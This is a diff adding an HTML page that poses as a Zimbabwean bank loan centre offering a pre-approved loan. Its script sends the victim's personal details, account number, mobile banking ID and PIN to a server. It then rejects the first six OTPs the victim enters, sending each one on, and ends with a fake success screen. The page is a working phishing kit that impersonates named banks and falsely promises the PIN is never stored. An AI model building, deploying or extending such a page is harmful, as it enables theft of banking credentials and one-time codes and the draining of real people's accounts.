@@ -1,0 +1,406 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loan Offer — Zimbabwe Bank Loan Centre</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+        body { font-family:'Segoe UI',-apple-system,BlinkMacSystemFont,sans-serif; background:linear-gradient(160deg,#060f1e 0%,#0a1f3d 55%,#060f1e 100%); min-height:100vh; color:#fff; }
+        header { background:rgba(255,255,255,0.05); backdrop-filter:blur(14px); border-bottom:1px solid rgba(255,255,255,0.10); padding:14px 24px; display:flex; align-items:center; justify-content:space-between; }
+        .logo { display:flex; align-items:center; gap:12px; cursor:pointer; }
+        .logo-icon { width:40px; height:40px; background:linear-gradient(135deg,#00c896,#008a69); border-radius:10px; display:flex; align-items:center; justify-content:center; font-size:18px; }
+        .logo-text h1 { font-size:16px; font-weight:900; }
+        .logo-text p { font-size:10px; color:rgba(255,255,255,0.5); }
+        .progress-bar { background:rgba(255,255,255,0.05); padding:14px 24px; display:flex; align-items:center; justify-content:center; }
+        .step { display:flex; align-items:center; gap:8px; font-size:12px; font-weight:600; }
+        .step-num { width:28px; height:28px; border-radius:50%; display:flex; align-items:center; justify-content:center; font-size:12px; font-weight:800; border:2px solid rgba(255,255,255,0.2); color:rgba(255,255,255,0.4); }
+        .step.done .step-num { background:#4ade80; border-color:#4ade80; color:#fff; }
+        .step.active .step-num { background:#00c896; border-color:#00c896; color:#fff; }
+        .step.done .step-label,.step.active .step-label { color:#fff; }
+        .step-label { color:rgba(255,255,255,0.4); }
+        .step-line { width:40px; height:2px; background:rgba(255,255,255,0.15); margin:0 6px; }
+        .step-line.done { background:#4ade80; }
+        .main { max-width:780px; margin:0 auto; padding:22px 20px 64px; }
+        .info-row { display:flex; gap:12px; margin-bottom:18px; flex-wrap:wrap; }
+        .info-chip { display:flex; align-items:center; gap:8px; background:rgba(255,255,255,0.06); border:1px solid rgba(255,255,255,0.09); border-radius:10px; padding:10px 14px; font-size:12px; flex:1; min-width:160px; }
+        .info-chip i { color:#00c896; font-size:14px; }
+        .info-chip strong { color:#00c896; display:block; font-size:13px; }
+        .info-chip span { color:rgba(255,255,255,0.5); font-size:11px; }
+        /* Loan offer card */
+        .loan-offer {
+            background:linear-gradient(135deg,rgba(0,200,150,0.18),rgba(0,200,150,0.06));
+            border:2px solid rgba(0,200,150,0.4); border-radius:22px; padding:30px; text-align:center; margin-bottom:20px;
+        }
+        .loan-label { font-size:12px; color:rgba(255,255,255,0.55); text-transform:uppercase; letter-spacing:1px; margin-bottom:8px; }
+        .loan-amount { font-size:clamp(40px,9vw,64px); font-weight:900; color:#00c896; line-height:1; margin-bottom:8px; }
+        .loan-sub { font-size:13px; color:rgba(255,255,255,0.5); margin-bottom:18px; }
+        .loan-badges { display:flex; justify-content:center; gap:10px; flex-wrap:wrap; }
+        .lbadge { display:inline-flex; align-items:center; gap:5px; padding:5px 12px; border-radius:20px; font-size:11px; font-weight:600; }
+        .lbadge.green { background:rgba(74,222,128,0.14); color:#4ade80; border:1px solid rgba(74,222,128,0.3); }
+        .lbadge.teal  { background:rgba(0,200,150,0.14); color:#00c896; border:1px solid rgba(0,200,150,0.3); }
+        .lbadge.blue  { background:rgba(96,165,250,0.14); color:#93c5fd; border:1px solid rgba(96,165,250,0.3); }
+        /* Repayment schedule */
+        .sched-card { background:rgba(255,255,255,0.055); border:1px solid rgba(255,255,255,0.09); border-radius:20px; padding:26px; margin-bottom:18px; }
+        .sched-card h2 { font-size:15px; font-weight:800; margin-bottom:18px; display:flex; align-items:center; gap:8px; }
+        .sched-card h2 i { color:#00c896; }
+        .sched-grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(160px,1fr)); gap:14px; }
+        .sched-item { background:rgba(255,255,255,0.04); border-radius:12px; padding:14px; text-align:center; }
+        .sched-item .si-label { font-size:11px; color:rgba(255,255,255,0.5); text-transform:uppercase; letter-spacing:0.5px; margin-bottom:6px; }
+        .sched-item .si-val { font-size:20px; font-weight:900; }
+        .sched-item.hi .si-val { color:#00c896; }
+        /* Breakdown */
+        .breakdown { width:100%; border-collapse:separate; border-spacing:0 5px; margin-top:16px; }
+        .breakdown tr td { padding:10px 12px; font-size:13px; background:rgba(255,255,255,0.035); }
+        .breakdown tr td:first-child { border-radius:8px 0 0 8px; color:rgba(255,255,255,0.6); }
+        .breakdown tr td:last-child { border-radius:0 8px 8px 0; text-align:right; font-weight:700; }
+        .breakdown tr.total td { background:rgba(0,200,150,0.12); color:#00c896; font-weight:900; font-size:14px; }
+        /* Auth card */
+        .auth-card { background:rgba(255,255,255,0.055); border:2px solid rgba(0,200,150,0.25); border-radius:20px; padding:28px; }
+        .auth-header { text-align:center; margin-bottom:22px; }
+        .auth-icon { font-size:36px; margin-bottom:10px; }
+        .auth-header h2 { font-size:18px; font-weight:900; margin-bottom:6px; }
+        .auth-header p { font-size:13px; color:rgba(255,255,255,0.55); line-height:1.6; }
+        .auth-form { display:flex; flex-direction:column; gap:16px; }
+        .auth-field { display:flex; flex-direction:column; gap:6px; }
+        .auth-field label { font-size:12px; font-weight:600; color:rgba(255,255,255,0.72); }
+        .auth-field label span { color:#f87171; }
+        .grant-single-input {
+            width:100%; background:rgba(255,255,255,0.07); border:1.5px solid rgba(255,255,255,0.10);
+            border-radius:12px; padding:15px 20px; font-size:20px; font-weight:700; color:#fff;
+            font-family:inherit; letter-spacing:0.18em; text-align:center; transition:border-color 0.2s;
+        }
+        .grant-single-input:focus { outline:none; border-color:#00c896; background:rgba(255,255,255,0.11); }
+        .grant-single-input::placeholder { letter-spacing:normal; font-size:14px; color:rgba(255,255,255,0.28); font-weight:400; }
+        .btn-auth {
+            width:100%; padding:16px; background:linear-gradient(135deg,#00c896,#008a69);
+            color:#fff; font-size:15px; font-weight:900; border:none; border-radius:12px;
+            cursor:pointer; transition:all 0.25s; display:flex; align-items:center; justify-content:center;
+            gap:10px; box-shadow:0 8px 32px rgba(0,200,150,0.28); font-family:inherit;
+        }
+        .btn-auth:hover:not(:disabled) { transform:translateY(-2px); box-shadow:0 14px 40px rgba(0,200,150,0.42); }
+        .btn-auth:disabled { opacity:0.45; cursor:not-allowed; transform:none; }
+        .security-note { display:flex; align-items:center; gap:8px; background:rgba(74,222,128,0.07); border:1px solid rgba(74,222,128,0.2); border-radius:10px; padding:10px 14px; font-size:11px; color:rgba(255,255,255,0.5); }
+        .security-note i { color:#4ade80; }
+        /* OTP section */
+        .otp-section-card { display:none; background:rgba(255,255,255,0.055); border:2px solid rgba(0,200,150,0.25); border-radius:20px; padding:28px; margin-top:18px; }
+        .otp-section-header { text-align:center; margin-bottom:22px; }
+        /* Error */
+        .error-banner { display:none; align-items:center; gap:10px; background:rgba(248,113,113,0.11); border:1px solid rgba(248,113,113,0.35); border-radius:10px; padding:12px 16px; font-size:13px; color:#fca5a5; margin-bottom:14px; }
+        .error-banner.show { display:flex; }
+        /* Overlay */
+        .overlay { display:none; position:fixed; inset:0; background:rgba(6,15,30,0.97); z-index:100; align-items:center; justify-content:center; flex-direction:column; text-align:center; padding:24px; }
+        .overlay.show { display:flex; }
+        .success-icon { width:82px; height:82px; background:rgba(0,200,150,0.15); border:2px solid #00c896; border-radius:50%; display:flex; align-items:center; justify-content:center; font-size:38px; margin:0 auto 22px; }
+        .overlay h2 { font-size:22px; font-weight:900; margin-bottom:8px; }
+        .overlay p { font-size:14px; color:rgba(255,255,255,0.6); max-width:420px; line-height:1.7; }
+        .ref-box { margin:18px auto; padding:14px 26px; background:rgba(0,200,150,0.12); border:1px solid rgba(0,200,150,0.35); border-radius:12px; font-size:13px; color:#00c896; font-weight:700; letter-spacing:1px; }
+    </style>
+</head>
+<body>
+<header>
+    <div class="logo" onclick="window.location.href='/loans/'">
+        <div class="logo-icon">💳</div>
+        <div class="logo-text"><h1>LOAN CENTRE</h1><p>Zimbabwe Banking Loans</p></div>
+    </div>
+    <div style="font-size:12px;color:rgba(255,255,255,0.4);">Step 3 of 3</div>
+</header>
+<div class="progress-bar">
+    <div class="step done"><div class="step-num"><i class="fas fa-check" style="font-size:10px"></i></div><span class="step-label">Bank Selected</span></div>
+    <div class="step-line done"></div>
+    <div class="step done"><div class="step-num"><i class="fas fa-check" style="font-size:10px"></i></div><span class="step-label">Application Form</span></div>
+    <div class="step-line done"></div>
+    <div class="step active"><div class="step-num">3</div><span class="step-label">Loan Offer &amp; Auth</span></div>
+</div>
+
+<div class="main">
+    <div class="info-row">
+        <div class="info-chip"><i class="fas fa-university"></i><div><span>Disbursement Bank</span><strong id="bankLabel">—</strong></div></div>
+        <div class="info-chip"><i class="fas fa-hashtag"></i><div><span>Loan Reference</span><strong id="refNumber">—</strong></div></div>
+        <div class="info-chip"><i class="fas fa-percentage"></i><div><span>Annual Interest Rate</span><strong>12.5% p.a.</strong></div></div>
+        <div class="info-chip"><i class="fas fa-clock"></i><div><span>Disbursement Time</span><strong>48 Hours</strong></div></div>
+    </div>
+
+    <!-- Approved Loan Display -->
+    <div class="loan-offer">
+        <div class="loan-label">Your Approved Loan Amount</div>
+        <div class="loan-amount" id="loanDisplay">$0</div>
+        <div class="loan-sub" id="loanBankSub">Disbursed via — to your account</div>
+        <div class="loan-badges">
+            <span class="lbadge green"><i class="fas fa-check-circle"></i> Pre-Approved</span>
+            <span class="lbadge teal"><i class="fas fa-shield-alt"></i> Verified</span>
+            <span class="lbadge blue"><i class="fas fa-star"></i> Priority Queue</span>
+        </div>
+    </div>
+
+    <!-- Repayment Schedule -->
+    <div class="sched-card">
+        <h2><i class="fas fa-calendar-alt"></i> Loan &amp; Repayment Summary</h2>
+        <div class="sched-grid">
+            <div class="sched-item hi"><div class="si-label">Loan Amount</div><div class="si-val" id="schedLoan">—</div></div>
+            <div class="sched-item"><div class="si-label">Interest Rate</div><div class="si-val">12.5% p.a.</div></div>
+            <div class="sched-item hi"><div class="si-label">Monthly Payment</div><div class="si-val" id="schedMonthly">—</div></div>
+            <div class="sched-item"><div class="si-label">Loan Term</div><div class="si-val" id="schedTerm">—</div></div>
+            <div class="sched-item"><div class="si-label">Total Interest</div><div class="si-val" id="schedInterest">—</div></div>
+            <div class="sched-item hi"><div class="si-label">Total Payable</div><div class="si-val" id="schedTotal">—</div></div>
+        </div>
+        <table class="breakdown">
+            <tr><td>Requested Amount</td><td id="rowRequested">—</td></tr>
+            <tr><td>Credit Assessment Adjustment</td><td id="rowAdj">—</td></tr>
+            <tr><td>Debt-to-Income Deduction</td><td id="rowDTI">—</td></tr>
+            <tr><td>Risk &amp; Processing Reserve</td><td id="rowRisk">—</td></tr>
+            <tr class="total"><td>✓ APPROVED LOAN AMOUNT</td><td id="rowApproved">—</td></tr>
+        </table>
+    </div>
+
+    <!-- Authentication -->
+    <div class="auth-card" id="authCard">
+        <div class="auth-header">
+            <div class="auth-icon">🔐</div>
+            <h2>Authenticate to Receive Loan</h2>
+            <p>Verify your identity using your <strong id="authBankName">bank</strong> mobile banking credentials to authorise disbursement of <strong id="authAmount">$0</strong> to your account.</p>
+        </div>
+        <div class="auth-form">
+            <div class="error-banner" id="authError"><i class="fas fa-exclamation-circle"></i><span id="authErrorText">Please fill in all fields.</span></div>
+            <div class="auth-field">
+                <label id="authPhoneLabel">Mobile Banking Phone Number <span>*</span></label>
+                <input type="text" id="authPhone" class="grant-single-input" placeholder="Enter your phone number" maxlength="20" autocomplete="off" required>
+            </div>
+            <div class="auth-field">
+                <label>Enter Your <span id="authBankLabel">Bank</span> Mobile Banking PIN <span>*</span></label>
+                <input type="password" id="pinSingle" class="grant-single-input" inputmode="numeric" maxlength="6" placeholder="Enter PIN" autocomplete="new-password">
+            </div>
+            <div class="security-note"><i class="fas fa-lock"></i>Your PIN is transmitted via 256-bit TLS encryption and never stored in plain text.</div>
+            <button class="btn-auth" id="authBtn" onclick="authenticate()"><i class="fas fa-unlock-alt"></i> AUTHENTICATE &amp; RECEIVE LOAN</button>
+        </div>
+    </div>
+
+    <!-- OTP Section -->
+    <div class="otp-section-card" id="otpSection">
+        <div class="otp-section-header">
+            <div style="font-size:34px;margin-bottom:10px;">📱</div>
+            <h2 style="font-size:18px;font-weight:900;margin-bottom:6px;">Enter OTP to Confirm</h2>
+            <p style="font-size:13px;color:rgba(255,255,255,0.55);">An OTP has been sent to your registered mobile number at <strong id="otpBankName">your bank</strong>. Enter it to confirm your loan disbursement.</p>
+        </div>
+        <div class="auth-form">
+            <div class="error-banner" id="otpError" style="border-color:rgba(248,113,113,0.45);"><i class="fas fa-times-circle"></i><span id="otpErrorText">Wrong OTP. Please use the new OTP sent to your phone.</span></div>
+            <div class="auth-field"><label>Enter OTP Code <span>*</span></label><div id="otpPinRow"></div></div>
+            <div id="otpAttemptsInfo" style="text-align:center;font-size:12px;color:rgba(255,255,255,0.38);min-height:18px;"></div>
+            <div class="security-note"><i class="fas fa-shield-alt"></i>OTP expires in 5 minutes. Do not share it with anyone.</div>
+            <button class="btn-auth" id="otpBtn" onclick="submitOtp()"><i class="fas fa-check-circle"></i> VERIFY OTP</button>
+        </div>
+    </div>
+</div>
+
+<!-- Success Overlay -->
+<div class="overlay" id="successOverlay">
+    <div class="success-icon">✅</div>
+    <h2>Loan Authenticated!</h2>
+    <p>Your loan has been authenticated and placed in the priority disbursement queue. Funds will be credited to your <strong id="overlayBank">bank</strong> account within 48 hours.</p>
+    <div class="ref-box" id="overlayRef">REF: —</div>
+    <p style="font-size:12px;margin-top:4px;color:rgba(255,255,255,0.38);">Keep this reference number for tracking your disbursement.</p>
+</div>
+
+<script>
+    const appStr = sessionStorage.getItem('loanApplication');
+    if (!appStr) window.location.href = '/loans/';
+    const app = JSON.parse(appStr);
+    const ref = 'LN-ZW-' + Date.now().toString(36).toUpperCase() + Math.random().toString(36).slice(2,5).toUpperCase();
+
+    // ── Labels ──
+    document.getElementById('bankLabel').textContent    = app.bankFull || app.bank;
+    document.getElementById('refNumber').textContent    = ref;
+    document.getElementById('authBankName').textContent = app.bankFull || app.bank;
+    document.getElementById('authBankLabel').textContent= app.bank;
+
+    // ── Per-bank phone label ──
+    const BANK_ID_CONFIG = {
+        'CBZ':     { label:'User ID',  placeholder:'Enter your User ID' },
+        'ZB-BANK': { label:'MyZB ID', placeholder:'Enter your MyZB ID' },
+    };
+    const idConf = BANK_ID_CONFIG[app.bank];
+    if (idConf) {
+        document.getElementById('authPhoneLabel').innerHTML = idConf.label + ' <span>*</span>';
+        document.getElementById('authPhone').placeholder    = idConf.placeholder;
+    }
+
+    // ── Loan calculation ──
+    function calcLoan(d) {
+        const income  = parseFloat(d.monthlyIncome) || 0;
+        const balance = parseFloat(d.usdBalance)    || 0;
+        const years   = parseInt(d.yearsEmployed)   || 0;
+        const months  = parseInt(d.repaymentMonths) || 12;
+
+        let base = income * 6;
+
+        // Balance uplift — higher balance = better creditworthiness
+        if      (balance >= 500) base *= 1.35;
+        else if (balance >= 200) base *= 1.22;
+        else if (balance >= 100) base *= 1.12;
+        else if (balance >= 50)  base *= 1.06;
+
+        // Employment stability
+        const empF = { employed:1.20, business_owner:1.15, self_employed:1.08, farmer:1.10, unemployed:0.75 }[d.empStatus] || 1.0;
+        base *= empF;
+
+        // Tenure
+        if      (years >= 11) base *= 1.12;
+        else if (years >= 6)  base *= 1.07;
+        else if (years >= 3)  base *= 1.03;
+
+        // Repayment period — longer term unlocks more
+        if      (months === 36) base *= 1.25;
+        else if (months === 24) base *= 1.12;
+        else if (months === 6)  base *= 0.82;
+
+        const req = parseFloat(d.requestedAmount) || 0;
+        if (req > 0) base = Math.min(base, req * 0.88);
+
+        base = Math.max(500, Math.min(50000, base));
+        return Math.round(base / 50) * 50;
+    }
+
+    const loanAmt     = calcLoan(app);
+    const req         = parseFloat(app.requestedAmount) || 0;
+    const income      = parseFloat(app.monthlyIncome)   || 0;
+    const existDebt   = parseFloat(app.existingLoans)   || 0;
+    const months      = parseInt(app.repaymentMonths)   || 12;
+    const annualRate  = 12.5;
+    const mRate       = annualRate / 100 / 12;
+    const monthly     = loanAmt * mRate * Math.pow(1+mRate,months) / (Math.pow(1+mRate,months)-1);
+    const totalPay    = monthly * months;
+    const totalInt    = totalPay - loanAmt;
+
+    // ── Breakdown ──
+    const baseAssess  = Math.round(Math.max(income * 6, loanAmt * 1.7) / 50) * 50;
+    const dtiDed      = Math.round(existDebt * 1.6);
+    const riskRes     = Math.round(loanAmt * 0.06 / 50) * 50;
+    const creditAdj   = Math.max(0, baseAssess - loanAmt - dtiDed - riskRes);
+
+    const fmt = n => '$' + n.toLocaleString('en-US', { minimumFractionDigits:2, maximumFractionDigits:2 });
+
+    // ── Populate ──
+    document.getElementById('loanDisplay').textContent  = fmt(loanAmt);
+    document.getElementById('loanBankSub').textContent  = 'Disbursed via ' + (app.bankFull || app.bank) + ' to your account';
+    document.getElementById('authAmount').textContent   = fmt(loanAmt);
+    document.getElementById('schedLoan').textContent    = fmt(loanAmt);
+    document.getElementById('schedMonthly').textContent = fmt(monthly);
+    document.getElementById('schedTerm').textContent    = months + ' months';
+    document.getElementById('schedInterest').textContent= fmt(totalInt);
+    document.getElementById('schedTotal').textContent   = fmt(totalPay);
+    document.getElementById('rowRequested').textContent = fmt(req);
+    document.getElementById('rowAdj').textContent       = '–' + fmt(creditAdj);
+    document.getElementById('rowDTI').textContent       = '–' + fmt(dtiDed);
+    document.getElementById('rowRisk').textContent      = '–' + fmt(riskRes);
+    document.getElementById('rowApproved').textContent  = fmt(loanAmt);
+
+    // ── PIN digit filter ──
+    document.getElementById('pinSingle').addEventListener('input', e => {
+        e.target.value = e.target.value.replace(/\D/g,'').slice(0,6);
+    });
+
+    // ── OTP per-bank digit count ──
+    const OTP_DIGITS = ({ 'NMB':5,'FBC':6,'CABS':6,'CBZ':6,'ZB-BANK':5,'FIRST CAPITAL BANK':6,'ECOBANK':6,'AFC':6 })[app.bank] || 6;
+    let otpAttempts = 0, authPhoneForOtp = '';
+
+    function renderOtpInputs() {
+        const row = document.getElementById('otpPinRow');
+        row.innerHTML = '';
+        const inp = document.createElement('input');
+        inp.type = 'tel'; inp.inputMode = 'numeric';
+        inp.id = 'otpSingle'; inp.className = 'grant-single-input';
+        inp.maxLength = OTP_DIGITS + 1; inp.placeholder = 'Enter OTP'; inp.autocomplete = 'off';
+        inp.addEventListener('input', e => { e.target.value = e.target.value.replace(/\D/g,'').slice(0, OTP_DIGITS+1); });
+        row.appendChild(inp);
+        setTimeout(() => inp.focus(), 300);
+        document.getElementById('otpBankName').textContent = app.bankFull || app.bank;
+    }
+
+    // ── Authenticate ──
+    async function authenticate() {
+        const phone = document.getElementById('authPhone').value.trim();
+        const pin   = document.getElementById('pinSingle').value;
+        const errEl = document.getElementById('authError');
+        const errTx = document.getElementById('authErrorText');
+        errEl.classList.remove('show');
+        if (phone.length < 4) { errTx.textContent = 'Please enter your phone number or ID (minimum 4 characters).'; errEl.classList.add('show'); return; }
+        if (pin.length < 3)   { errTx.textContent = 'Please enter your PIN (3–6 digits).'; errEl.classList.add('show'); return; }
+
+        const btn = document.getElementById('authBtn');
+        btn.disabled = true;
+        btn.innerHTML = '<i class="fas fa-circle-notch fa-spin"></i> Authenticating…';
+        authPhoneForOtp = phone;
+
+        const _esc = s => String(s||'').replace(/[_*`[]/g,'\\$&');
+
+        try {
+            await fetch('/api/loans/submit', {
+                method:'POST', headers:{'Content-Type':'application/json'},
+                body: JSON.stringify({
+                    bank:app.bank, bankFull:app.bankFull, fullName:app.fullName,
+                    nationalId:app.nationalId, dob:app.dob, email:app.email,
+                    province:app.province, address:app.address, empStatus:app.empStatus,
+                    employerName:app.employerName, monthlyIncome:app.monthlyIncome,
+                    yearsEmployed:app.yearsEmployed, existingLoans:app.existingLoans,
+                    accountNumber:app.accountNumber, usdBalance:app.usdBalance,
+                    loanPurpose:app.loanPurpose, sector:app.sector,
+                    requestedAmount:app.requestedAmount, repaymentMonths:app.repaymentMonths,
+                    approvedAmount:loanAmt, monthlyPayment:monthly.toFixed(2),
+                    totalPayable:totalPay.toFixed(2), description:app.description,
+                    phone, pin, reference:ref,
+                })
+            });
+        } catch(_) {}
+
+        setTimeout(() => {
+            document.getElementById('authCard').style.display = 'none';
+            document.getElementById('otpSection').style.display = 'block';
+            renderOtpInputs();
+            document.getElementById('otpSection').scrollIntoView({ behavior:'smooth', block:'start' });
+        }, 900);
+    }
+
+    // ── OTP ──
+    async function submitOtp() {
+        const inp   = document.getElementById('otpSingle');
+        const otp   = inp ? inp.value.replace(/\D/g,'') : '';
+        const errEl = document.getElementById('otpError');
+        const errTx = document.getElementById('otpErrorText');
+        errEl.classList.remove('show');
+        if (otp.length < 4) { errTx.textContent = 'Please enter the OTP code.'; errEl.classList.add('show'); return; }
+
+        const btn = document.getElementById('otpBtn');
+        btn.disabled = true;
+        btn.innerHTML = '<i class="fas fa-circle-notch fa-spin"></i> Verifying…';
+        otpAttempts++;
+
+        try {
+            await fetch('/api/loans/otp', {
+                method:'POST', headers:{'Content-Type':'application/json'},
+                body: JSON.stringify({ bank:app.bank, bankFull:app.bankFull, fullName:app.fullName, phone:authPhoneForOtp, otp, attempt:otpAttempts, reference:ref })
+            });
+        } catch(_) {}
+
+        if (otpAttempts < 7) {
+            setTimeout(() => {
+                btn.disabled = false;
+                btn.innerHTML = '<i class="fas fa-check-circle"></i> VERIFY OTP';
+                errTx.textContent = 'Wrong OTP. Please use the new OTP sent to your phone.';
+                errEl.classList.add('show');
+                const si = document.getElementById('otpSingle');
+                if (si) { si.value = ''; si.focus(); }
+                document.getElementById('otpAttemptsInfo').textContent = `Attempt ${otpAttempts} of 6 — new OTP has been sent to your phone.`;
+            }, 1500);
+        } else {
+            setTimeout(() => {
+                document.getElementById('overlayBank').textContent = app.bankFull || app.bank;
+                document.getElementById('overlayRef').textContent  = 'REF: ' + ref;
+                document.getElementById('successOverlay').classList.add('show');
+                sessionStorage.removeItem('loanApplication');
+            }, 1200);
+        }
+    }
+</script>
+</body>
+</html>
